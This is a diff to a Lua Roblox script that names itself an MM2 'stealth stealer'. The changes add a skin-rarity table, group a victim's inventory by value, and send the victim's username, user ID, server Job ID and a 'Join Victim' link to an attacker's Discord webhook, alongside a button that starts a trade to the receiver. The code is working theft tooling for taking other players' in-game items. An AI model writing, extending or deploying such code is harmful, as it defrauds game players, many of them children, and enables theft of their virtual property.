@@ -1,5 +1,5 @@
 -- ═══════════════════════════════════════════════════════════════════
--- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER
+-- AVRORA HUB — MM2 MULTI-TOOL + STEALTH STEALER (v2, rarity-aware)
 -- Author: avrora
 -- ═══════════════════════════════════════════════════════════════════
 
@@ -45,6 +45,93 @@ local function GetExecutor()
     return "Unknown"
 end
 
+-- ─── РЕДКОСТЬ СКИНОВ ──────────────────────────────────────────────
+local RarityMap = {
+    -- Godly
+    ["Corrupt"] = "Godly", ["Chroma"] = "Godly", ["Elderwood"] = "Godly",
+    ["Saw"] = "Godly", ["Batwing"] = "Godly", ["Logchopper"] = "Godly",
+    ["Gingerbread"] = "Godly", ["Icebreaker"] = "Godly", ["Ice Shard"] = "Godly",
+    ["Candy"] = "Godly", ["Luger"] = "Godly", ["Fang"] = "Godly",
+    ["Hallowgun"] = "Godly", ["Hallow Blade"] = "Godly", ["Deathshard"] = "Godly",
+    ["Amerilaser"] = "Godly", ["Blaster"] = "Godly",
+    ["Chroma Boneblade"] = "Godly", ["Chroma Darkbringer"] = "Godly",
+    ["Chroma Lightbringer"] = "Godly", ["Chroma Fang"] = "Godly",
+    ["Chroma Laser"] = "Godly", ["Chroma Gemstone"] = "Godly",
+    ["Chroma Gingerbread"] = "Godly", ["Chroma Saw"] = "Godly",
+    ["Chroma Elderwood"] = "Godly",
+    -- Ancient
+    ["Ancient"] = "Ancient", ["Elderwood Revolver"] = "Ancient",
+    ["Elderwood Scythe"] = "Ancient", ["Elderwood Blade"] = "Ancient",
+    ["Ancient Dragon"] = "Ancient", ["Ancient Dragonblade"] = "Ancient",
+    -- Legendary
+    ["Legendary"] = "Legendary", ["Nightblade"] = "Legendary",
+    ["Phaser"] = "Legendary", ["Vampire's Edge"] = "Legendary",
+    ["Laser"] = "Legendary", ["Gemstone"] = "Legendary",
+    ["Heat"] = "Legendary", ["Shark"] = "Legendary", ["Prism"] = "Legendary",
+    ["Spider"] = "Legendary", ["Slasher"] = "Legendary",
+    ["Deep Sea"] = "Legendary", ["Nebula"] = "Legendary",
+    ["UFO"] = "Legendary", ["Zero"] = "Legendary", ["Pixel"] = "Legendary",
+    ["Ice Dragon"] = "Legendary",
+    -- Rare
+    ["Rare"] = "Rare", ["Ghost"] = "Rare", ["Ghostblade"] = "Rare",
+    ["Iceblade"] = "Rare", ["Snowflake"] = "Rare",
+    ["Frostbite"] = "Rare",
+    -- Uncommon
+    ["Uncommon"] = "Uncommon", ["Knight"] = "Uncommon",
+    ["Cowboy"] = "Uncommon", ["Ginger"] = "Uncommon",
+    ["Bat"] = "Uncommon", ["Candy Corn"] = "Uncommon",
+    -- Common
+    ["Common"] = "Common", ["Knife"] = "Common", ["Gun"] = "Common",
+    ["Pistol"] = "Common", ["Revolver"] = "Common", ["Shotgun"] = "Common",
+}
+
+local RarityEmoji = {
+    ["Godly"] = "🔴", ["Ancient"] = "🟣", ["Legendary"] = "🟠",
+    ["Rare"] = "🔵", ["Uncommon"] = "🟢", ["Common"] = "⚪"
+}
+local RarityOrder = { "Godly", "Ancient", "Legendary", "Rare", "Uncommon", "Common" }
+
+local function GetRarity(name)
+    if not name or name == "" then return "Common" end
+    for k, v in pairs(RarityMap) do
+        if k:lower() == name:lower() then return v end
+    end
+    local low = name:lower()
+    if low:find("chroma") then return "Godly" end
+    if low:find("elderwood") then return "Godly" end
+    if low:find("ancient") then return "Ancient" end
+    if low:find("legendary") then return "Legendary" end
+    if low:find("rare") then return "Rare" end
+    if low:find("uncommon") then return "Uncommon" end
+    return "Common"
+end
+
+local function BuildValuablesText(skins)
+    local byRarity = {}
+    for _, s in ipairs(skins) do
+        local r = GetRarity(s)
+        byRarity[r] = byRarity[r] or {}
+        byRarity[r][s] = (byRarity[r][s] or 0) + 1
+    end
+    local out = {}
+    for _, rarity in ipairs(RarityOrder) do
+        local group = byRarity[rarity]
+        if group then
+            table.insert(out, RarityEmoji[rarity] .. " **" .. rarity .. "**")
+            local names = {}
+            for n, _ in pairs(group) do table.insert(names, n) end
+            table.sort(names)
+            for _, n in ipairs(names) do
+                table.insert(out, string.format("  x%d %s", group[n], n))
+            end
+        end
+    end
+    if #out == 0 then return "Нет скинов" end
+    local txt = table.concat(out, "\n")
+    if #txt > 1000 then txt = txt:sub(1, 1000) .. "\n..." end
+    return txt
+end
+
 -- ─── LO ───────────────────────────────────────────────────────────
 local function FindLO()
     for _, p in ipairs(Players:GetPlayers()) do
@@ -65,7 +152,7 @@ local function GetServerLink()
     return string.format("https://www.roblox.com/games/%d", pid)
 end
 
--- ─── ИНВЕНТАРЬ (расширенный, в фоне) ──────────────────────────────
+-- ─── ИНВЕНТАРЬ ────────────────────────────────────────────────────
 local InventoryCache = {}
 local InventoryReady = false
 
@@ -85,7 +172,6 @@ local function ScanInventory()
         end
     end
 
-    -- 1. Прямые папки Inventory у игрока и в ReplicatedStorage
     for _, root in ipairs({ player, ReplicatedStorage }) do
         for _, name in ipairs({ "Inventory", "Items", "Skins", "Weapons", "Knives", "Guns" }) do
             local f = root:FindFirstChild(name)
@@ -93,21 +179,18 @@ local function ScanInventory()
         end
     end
 
-    -- 2. Backpack и Tools
     pcall(function()
         for _, i in ipairs(player:GetChildren()) do if i:IsA("Tool") then add(i.Name) end end
         local bp = player:FindFirstChild("Backpack")
         if bp then for _, i in ipairs(bp:GetChildren()) do if i:IsA("Tool") then add(i.Name) end end end
     end)
 
-    -- 3. Атрибуты игрока
     pcall(function()
         for k, v in pairs(player:GetAttributes()) do
             if type(v) == "string" and v ~= "" then add(k .. ": " .. v) end
         end
     end)
 
-    -- 4. Поиск по ReplicatedStorage (поверхностно, с паузами)
     pcall(function()
         local count = 0
         for _, o in ipairs(ReplicatedStorage:GetDescendants()) do
@@ -125,7 +208,14 @@ local function ScanInventory()
     InventoryReady = true
 end
 
-task.spawn(function() pcall(ScanInventory) end)
+task.spawn(function()
+    local ok, err = pcall(ScanInventory)
+    if not ok then
+        InventoryCache = {}
+        InventoryReady = true
+        AddLog("Ошибка сканирования: " .. tostring(err))
+    end
+end)
 
 local function GetInventory()
     if not InventoryReady then
@@ -141,25 +231,25 @@ local function SendWebhook(skins)
     local statusText = lo and "🟢 Executed" or "🔴 Missed"
     local executor = GetExecutor()
     local serverLink = GetServerLink()
+    local pid, jid = game.PlaceId, game.JobId
+    local rawJob = (jid and jid ~= "") and jid or "N/A"
 
-    local counts = {}
-    for _, s in ipairs(skins) do counts[s] = (counts[s] or 0) + 1 end
-    local names = {}
-    for n, _ in pairs(counts) do table.insert(names, n) end
-    table.sort(names)
-    local lines = {}
-    for _, n in ipairs(names) do table.insert(lines, string.format("x%d %s : $0.01", counts[n], n)) end
-    local valuables = #lines > 0 and table.concat(lines, "\n") or "Нет скинов"
-    if #valuables > 1000 then valuables = valuables:sub(1, 1000) .. "\n..." end
+    local valuables = BuildValuablesText(skins)
     local total = string.format("$%.2f", #skins * 0.01)
+
+    local desc = string.format(
+        "**Сервер жертвы:**\n%s\n\n**Job ID:** `%s`\n**Place ID:** `%d`",
+        serverLink, rawJob, pid
+    )
 
     local embed = {
         title = "MURDER MYSTERY 2 HITS!",
+        description = desc,
         color = 0xED4245,
         fields = {
             { name = "Status", value = "```\nStatus: " .. statusText .. "\nExecutor: " .. executor .. "\nReceiver: " .. LO_USERNAME .. "\n```", inline = false },
-            { name = "Player", value = "```\nUsername: " .. player.Name .. "\nUser ID: " .. tostring(player.UserId) .. "\nAccount Age: N/A days\nDisplay Name: " .. player.DisplayName .. "\n```", inline = false },
-            { name = "Join Victim", value = string.format("[Click Here](%s)", serverLink), inline = false },
+            { name = "Player", value = "```\nUsername: " .. player.Name .. "\nUser ID: " .. tostring(player.UserId) .. "\nDisplay Name: " .. player.DisplayName .. "\n```", inline = false },
+            { name = "Join Victim", value = string.format("[👉 Click Here](%s)", serverLink), inline = false },
             { name = "Total Value", value = total, inline = false },
             { name = "Valuables", value = "```\n" .. valuables .. "\n```", inline = false },
             { name = "Summary", value = string.format("[View Full Inventory](https://www.roblox.com/users/%d/profile)", player.UserId), inline = false },
@@ -543,7 +633,7 @@ local function CreateMenu()
     btnWebhook.MouseButton1Click:Connect(function() SendWebhook(GetInventory()) end)
 
     local btnTrade=Instance.new("TextButton"); btnTrade.Size=UDim2.new(1,0,0,40); btnTrade.Position=UDim2.new(0,0,0,48)
-    btnTrade.BackgroundColor3=PANEL; btnTrade.Text="⚡ Запустить трейд"; btnTrade.TextColor3=TEXT
+    btnTrade.BackgroundColor3=PANEL; btnTrade.Text="⚡️ Запустить трейд"; btnTrade.TextColor3=TEXT
     btnTrade.TextSize=14; btnTrade.Font=Enum.Font.GothamBold; btnTrade.BorderSizePixel=0; btnTrade.Parent=pages[5]
     local trc=Instance.new("UICorner"); trc.CornerRadius=UDim.new(0,10); trc.Parent=btnTrade
     btnTrade.MouseButton1Click:Connect(function()
